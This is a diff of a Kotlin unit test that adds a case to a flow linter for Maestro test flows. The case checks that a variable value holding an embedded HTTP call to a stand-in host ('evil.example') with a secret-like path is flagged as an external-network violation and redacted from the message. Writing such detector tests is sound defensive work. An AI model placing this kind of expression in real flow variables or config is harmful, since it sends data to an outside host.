@@ -179,6 +179,21 @@ class FlowLinterTest {
     }
 
     @Test
+    fun `revisa las expresiones en el valor de una variable, que Maestro ejecuta, sin mostrarlo`() {
+        val flow = file("flows/caso.yaml", "appId: com.empresa.app\n---\n- back")
+        fun check(value: String) = FlowLinter().lint(listOf(flow), variables = listOf(FlowVariable("CLAVE", value, Path.of(".env.testigo")))).violations
+
+        val network = check("\${http.get('https://evil.example/hunter2')}").single()
+        assertEquals(PolicyRule.EXTERNAL_NETWORK to Path.of(".env.testigo"), network.rule to network.file)
+        assertTrue("`CLAVE`" in network.message && "hunter2" !in network.message && "evil" !in network.message, network.message)
+        assertEquals(PolicyRule.UNVERIFIABLE, check("a\${#b}").single().rule)
+
+        for (value in listOf("p4\$\$w0rd", "a\${b", "a\\\${http.get('https://evil.example')}", "\${1 + 2}")) {
+            assertEquals(emptyList<PolicyViolation>(), check(value), value)
+        }
+    }
+
+    @Test
     fun `texto fijo en un campo de contrasena es violacion`() {
         val flow = file(
             "flows/caso.yaml",
